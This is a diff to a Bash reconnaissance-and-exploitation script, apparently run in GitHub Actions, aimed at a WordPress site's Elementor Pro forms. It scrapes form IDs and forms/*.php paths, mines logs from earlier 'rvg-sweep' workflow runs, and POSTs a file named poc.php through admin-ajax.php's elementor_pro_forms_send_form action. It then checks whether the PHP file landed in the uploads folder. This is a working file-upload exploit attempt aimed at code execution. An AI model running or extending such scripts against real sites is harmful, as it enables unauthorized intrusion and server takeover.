@@ -140,6 +140,9 @@ if [[ -n "$LINK" ]]; then
   grep -oiE "[^\"' <>]*forms/[^\"' <>]*\.php" "$LAST" 2>/dev/null | sort -u | head -25 | tee -a "$LOG" || true
   grep -oiE "[^\"' <>]*forms/[^\"' <>]*\.php" "$LAST" 2>/dev/null | sort -u | head -25 > "$OUT/rendered.forms"
   say "-- rendered: refs forms/*.php unicas=$(wc -l < "$OUT/rendered.forms" 2>/dev/null | tr -d ' ')"
+  say "-- rendered: refs 'elementor/forms' (qqs):"
+  grep -oiE "[^\"' <>]*elementor/forms[^\"' <>]*" "$LAST" 2>/dev/null | sort -u | head -10 | tee -a "$LOG" || true
+  say "-- rendered: data-id do form: $(grep -oE 'data-id="[0-9a-z]+"' "$LAST" 2>/dev/null | sort -u | head -5 | tr '\n' ' ')"
 fi
 
 # ---------- fallback rest_route (WAF pode barrar /wp-json/) ----------
@@ -168,12 +171,17 @@ head -c 300 "$LAST" 2>/dev/null | tr '\n' ' ' | tee -a "$LOG"; echo
 
 # ---------- 9) nomes citados em runs anteriores do rvg-sweep (log via API) ----------
 if [[ -n "${GITHUB_TOKEN:-}" && -n "${GITHUB_REPOSITORY:-}" ]]; then
+  API="${GITHUB_API_URL:-https://api.github.com}"
   gh(){ curl -sL --max-time 20 -H "Authorization: Bearer $GITHUB_TOKEN" -H "Accept: application/vnd.github+json" "$1" 2>/dev/null; }
-  srun="$(gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/workflows/rvg-sweep.yml/runs?per_page=3" | jq -r '.workflow_runs[0].id // empty' 2>/dev/null)"
+  gh "$API/repos/$GITHUB_REPOSITORY/actions/workflows/rvg-sweep.yml/runs?per_page=3" > "$OUT/sweep_runs.json" 2>/dev/null || true
+  srun="$(jq -r '.workflow_runs[0].id // empty' "$OUT/sweep_runs.json" 2>/dev/null)"
+  say "-- sec9: runs api bytes=$(wc -c < "$OUT/sweep_runs.json" 2>/dev/null | tr -d ' ') srun='$srun' head=$(head -c 120 "$OUT/sweep_runs.json" 2>/dev/null | tr '\n' ' ')"
   if [[ -n "$srun" ]]; then
-    sjid="$(gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/runs/$srun/jobs" | jq -r '.jobs[0].id // empty' 2>/dev/null)"
+    gh "$API/repos/$GITHUB_REPOSITORY/actions/runs/$srun/jobs" > "$OUT/sweep_jobs.json" 2>/dev/null || true
+    sjid="$(jq -r '.jobs[0].id // empty' "$OUT/sweep_jobs.json" 2>/dev/null)"
+    say "-- sec9: jobs api srun=$srun sjid='$sjid'"
     if [[ -n "$sjid" ]]; then
-      gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/jobs/$sjid/logs" > "$OUT/sweep.log.gh" 2>/dev/null || true
+      gh "$API/repos/$GITHUB_REPOSITORY/actions/jobs/$sjid/logs" > "$OUT/sweep.log.gh" 2>/dev/null || true
       grep -oE 'forms/[0-9a-f]{8,16}\.php' "$OUT/sweep.log.gh" 2>/dev/null | sed 's|forms/||' | sort -u | head -30 > "$OUT/sweeplog.forms" || true
       say "-- log rvg-sweep run#$srun: $(wc -c < "$OUT/sweep.log.gh" 2>/dev/null | tr -d ' ') bytes; nomes forms/*.php citados: $(wc -l < "$OUT/sweeplog.forms" 2>/dev/null | tr -d ' ')"
       head -20 "$OUT/sweeplog.forms" | tee -a "$LOG" || true
@@ -214,12 +222,15 @@ then
     -F "form_fields[message]=Round3 probe." \
     -F "form_fields[assunto_ouvidoria]=Elogio" -F "form_fields[tipo_pessoa]=Pessoa fisica" \
     -F "form_fields[field_1c798fe]=12.345.678/0001-90" -F "form_fields[field_9860879]=12.345.678/0001-90" \
-    -F "form_fields[field_15bd7d3]=(62)99999-9999" \
+    -F "form_fields[field_15bd7d3]=62-99999-9999" \
     -F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=poc.php" 2>/dev/null)" || acode="ERR"
   say "== [AJAX-POST] admin-ajax.php elementor_pro_forms_send_form => $acode"
   head -c 600 "$OUT/ajax_resp.txt" 2>/dev/null | tr '\n' ' ' | tee -a "$LOG"; echo
   grep -oE '[0-9a-f]{8,16}\.php' "$OUT/ajax_resp.txt" 2>/dev/null | sort -u | head -20 | tee -a "$LOG" || true
   grep -oiE "[^\"' <>]*\.php[^\"' <>]*" "$OUT/ajax_resp.txt" 2>/dev/null | sort -u | head -10 | tee -a "$LOG" || true
+  # depois do POST: poc.php pode ter sido criado agora
+  probe "poc-after-ajax" "$FORMS"'poc.php/'
+  poc_names "$LAST" "after"
 fi
 
 # Wayback CDX (bonus - host externo, de graca)
